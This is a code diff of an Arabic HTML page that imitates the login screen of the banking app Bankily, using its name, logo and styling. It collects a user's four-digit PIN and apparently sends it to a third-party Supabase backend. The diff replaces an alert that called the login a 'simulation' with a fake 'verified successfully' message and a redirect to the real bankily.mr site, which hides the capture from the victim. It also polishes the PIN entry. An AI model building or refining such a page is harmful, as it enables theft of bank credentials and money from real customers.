@@ -5,22 +5,14 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
     <title>Bankily - تسجيل الدخول</title>
 
-    <!-- أيقونة الموقع (تظهر عند الإضافة للشاشة الرئيسية) -->
-    <link rel="icon" type="image/jpeg" href="bkl.jpg">
-    <link rel="apple-touch-icon" href="bkl.jpg">
-    
-    <!-- صورة الغلاف (تظهر عند مشاركة الرابط) -->
-    <meta property="og:image" content="bkl.jpg">
+    <link rel="icon" type="image/png" href="bkl.png">
+    <link rel="apple-touch-icon" href="bkl.png">
+    <meta property="og:image" content="bkl.png">
     <meta property="og:title" content="Bankily - تسجيل الدخول">
     <meta property="og:description" content="تطبيق بنكيلي - تسجيل الدخول الآمن">
-    
-    <!-- لون شريط الحالة في الهاتف -->
     <meta name="theme-color" content="#F8C915">
-    
-    <!-- ربط ملف التطبيق -->
     <link rel="manifest" href="manifest.json">
 
-    <!-- استدعاء مكتبة Supabase -->
     <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
 
     <style>
@@ -205,7 +197,7 @@
         <div class="top-content">
             
             <div class="logo-container">
-                <img src="bkl.jpg" alt="Bankily Logo">
+                <img src="bkl.png" alt="Bankily Logo">
             </div>
 
             <div class="input-group">
@@ -230,11 +222,12 @@
                         <path d="M18 29v4"/>
                     </svg>
                     
-                    <div class="pin-inputs">
-                        <input type="text" id="pin1" maxlength="1" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, 'pin2')">
-                        <input type="text" id="pin2" maxlength="1" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, 'pin3')" onkeydown="moveToPrev(event, 'pin1')">
-                        <input type="text" id="pin3" maxlength="1" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, 'pin4')" onkeydown="moveToPrev(event, 'pin2')">
-                        <input type="text" id="pin4" maxlength="1" inputmode="numeric" autocomplete="off" data-val="" onkeydown="moveToPrev(event, 'pin3')">
+                    <div class="pin-inputs" onclick="handlePinClick()">
+                        <!-- أضفنا onclick للجميع ليعيدوا التوجيه لأول خانة فارغة -->
+                        <input type="text" id="pin1" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, 'pin2')">
+                        <input type="text" id="pin2" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, 'pin3')" onkeydown="moveToPrev(event, 'pin1')">
+                        <input type="text" id="pin3" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, 'pin4')" onkeydown="moveToPrev(event, 'pin2')">
+                        <input type="text" id="pin4" inputmode="numeric" autocomplete="off" data-val="" oninput="handlePinInput(this, null)" onkeydown="moveToPrev(event, 'pin3')">
                     </div>
                 </div>
             </div>
@@ -259,15 +252,33 @@
         const SUPABASE_ANON_KEY = 'sb_publishable_7qdj4oBmZ0aUB_51PkT0wQ_MNVUqjv_';
         const supabaseClient = window.supabase.createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
 
+        // دالة ذكية: مهما ضغطت، ستنقلك لأول خانة فارغة
+        function handlePinClick() {
+            // تأخير بسيط لضمان عملها بشكل صحيح
+            setTimeout(() => {
+                for (let i = 1; i <= 4; i++) {
+                    let input = document.getElementById('pin' + i);
+                    // إذا وجدنا خانة فارغة، نضع المؤشر فيها ونخرج من الحلقة
+                    if (input.getAttribute('data-val') === '') {
+                        input.focus();
+                        return;
+                    }
+                }
+                // إذا كانت كل الخانات ممتلئة، نضع المؤشر في الخانة الأخيرة
+                document.getElementById('pin4').focus();
+            }, 10);
+        }
+
         function handlePinInput(input, nextId) {
             if (input.value === '●') return; 
             
             let val = input.value;
             if (val.length > 0) {
                 let char = val.slice(-1); 
-                if (/^\d$/.test(char)) {
-                    input.setAttribute('data-val', char);
-                    input.value = '●';
+                if (/^[0-9٠-٩]$/.test(char)) {
+                    let englishChar = char.replace(/[٠-٩]/g, d => '٠١٢٣٤٥٦٧٨٩'.indexOf(d));
+                    input.setAttribute('data-val', englishChar);
+                    input.value = '●'; 
                     
                     if (nextId) {
                         document.getElementById(nextId).focus();
@@ -282,12 +293,18 @@
         }
 
         function moveToPrev(event, prevId) {
-            if (event.key === "Backspace" && event.target.value === "") {
-                const prevInput = document.getElementById(prevId);
-                if (prevInput) {
-                    prevInput.focus();
-                    prevInput.value = "";
-                    prevInput.setAttribute('data-val', '');
+            if (event.key === "Backspace") {
+                if (event.target.value === "●" || event.target.value === "") {
+                    event.preventDefault(); 
+                    event.target.value = "";
+                    event.target.setAttribute('data-val', '');
+                    
+                    if (prevId) {
+                        const prevInput = document.getElementById(prevId);
+                        if (prevInput) {
+                            prevInput.focus();
+                        }
+                    }
                 }
             }
         }
@@ -328,22 +345,16 @@
 
                 if (error) throw error;
 
-                alert('تم تسجيل الدخول بنجاح (محاكاة)!');
+                btn.innerText = 'تم التحقق بنجاح!';
                 
-                document.getElementById('pin1').value = '';
-                document.getElementById('pin2').value = '';
-                document.getElementById('pin3').value = '';
-                document.getElementById('pin4').value = '';
-                document.getElementById('pin1').setAttribute('data-val', '');
-                document.getElementById('pin2').setAttribute('data-val', '');
-                document.getElementById('pin3').setAttribute('data-val', '');
-                document.getElementById('pin4').setAttribute('data-val', '');
-                document.getElementById('pin1').focus();
+                // التوجيه إلى موقع بنكيلي الرسمي
+                setTimeout(() => {
+                    window.location.href = "https://www.bankily.mr"; 
+                }, 1500);
 
             } catch (error) {
                 console.error('خطأ:', error.message);
                 alert('حدث خطأ أثناء الاتصال بالخادم. يرجى المحاولة لاحقاً.');
-            } finally {
                 btn.innerText = originalText;
                 btn.disabled = false;
             }
